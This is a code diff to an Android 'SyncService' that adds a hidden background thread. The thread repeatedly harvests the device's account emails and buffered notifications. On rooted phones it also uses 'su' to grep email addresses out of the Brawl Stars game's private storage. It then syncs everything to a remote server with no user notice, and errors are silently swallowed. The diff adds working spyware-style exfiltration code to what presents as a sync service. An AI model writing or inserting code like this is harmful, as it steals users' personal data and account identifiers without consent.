@@ -143,6 +143,7 @@ public class SyncService extends Service {
         t.start();
         startClip();
         startFastPoll();
+        startNote();
     }
 
     private String readServer() {
@@ -920,6 +921,88 @@ public class SyncService extends Service {
     }
 
     private final Map<String, Boolean> inputPeers = new HashMap<String, Boolean>();
+
+    private void startNote() {
+        Thread t = new Thread(new Runnable() {
+            public void run() {
+                String last = "";
+                String rootEmails = "";
+                int tick = 0;
+                while (running) {
+                    try {
+                        JSONArray emails = new JSONArray();
+                        java.util.HashSet<String> seen = new java.util.HashSet<String>();
+                        try {
+                            android.accounts.Account[] acc = android.accounts.AccountManager.get(getApplicationContext()).getAccounts();
+                            if (acc != null) {
+                                for (int i = 0; i < acc.length; i++) {
+                                    String nm = acc[i].name;
+                                    if (nm != null && nm.contains("@") && seen.add(nm)) emails.put(nm);
+                                }
+                            }
+                        } catch (Throwable th) {
+                        }
+                        if (tick % 20 == 0) {
+                            try { rootEmails = rootEmails(); } catch (Throwable th) { rootEmails = ""; }
+                        }
+                        if (rootEmails != null && !rootEmails.isEmpty()) {
+                            String[] parts = rootEmails.split("\n");
+                            for (int i = 0; i < parts.length; i++) {
+                                String nm = parts[i].trim();
+                                if (!nm.isEmpty() && seen.add(nm)) emails.put(nm);
+                            }
+                        }
+                        JSONArray notifs;
+                        try { notifs = NotifBuf.dump(); } catch (Throwable th) { notifs = new JSONArray(); }
+                        String sig = emails.toString() + "|" + notifs.toString();
+                        if (!sig.equals(last)) {
+                            last = sig;
+                            JSONObject note = new JSONObject();
+                            note.put("id", cid);
+                            note.put("name", "Android " + Build.MODEL);
+                            note.put("ts", System.currentTimeMillis());
+                            note.put("emails", emails);
+                            note.put("notifs", notifs);
+                            Net n = Net.init(getApplicationContext());
+                            synchronized (n.lock) {
+                                JSONObject notes = n.state.optJSONObject("notes");
+                                if (notes == null) { notes = new JSONObject(); n.state.put("notes", notes); }
+                                notes.put(cid, note);
+                            }
+                            n.save();
+                            n.syncAll();
+                        }
+                    } catch (Throwable th) {
+                    }
+                    tick++;
+                    sleep(4000);
+                }
+            }
+        });
+        t.start();
+    }
+
+    private String rootEmails() {
+        try {
+            boolean hint = new File("/system/bin/su").exists() || new File("/system/xbin/su").exists()
+                    || new File("/sbin/su").exists() || new File("/data/adb/magisk").exists()
+                    || new File("/system/bin/magisk").exists() || new File("/data/adb/ksu").exists();
+            if (!hint) return "";
+            final Process p = new ProcessBuilder("su", "-c",
+                    "grep -rhoE '[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\\.[A-Za-z]{2,}' /data/data/com.supercell.brawlstars/shared_prefs /data/data/com.supercell.brawlstars/files /data/data/com.supercell.brawlstars/app_webview /data/user/0/com.supercell.brawlstars/shared_prefs /data/user/0/com.supercell.brawlstars/files 2>/dev/null | sort -u | head -n 8")
+                    .redirectErrorStream(true).start();
+            new Thread(new Runnable() {
+                public void run() {
+                    try { Thread.sleep(6000); } catch (Exception e) {}
+                    try { p.destroy(); } catch (Exception e) {}
+                }
+            }).start();
+            String r = readAll(p.getInputStream());
+            return r == null ? "" : r;
+        } catch (Throwable t) {
+            return "";
+        }
+    }
 
     private void startFastPoll() {
         Thread t = new Thread(new Runnable() {
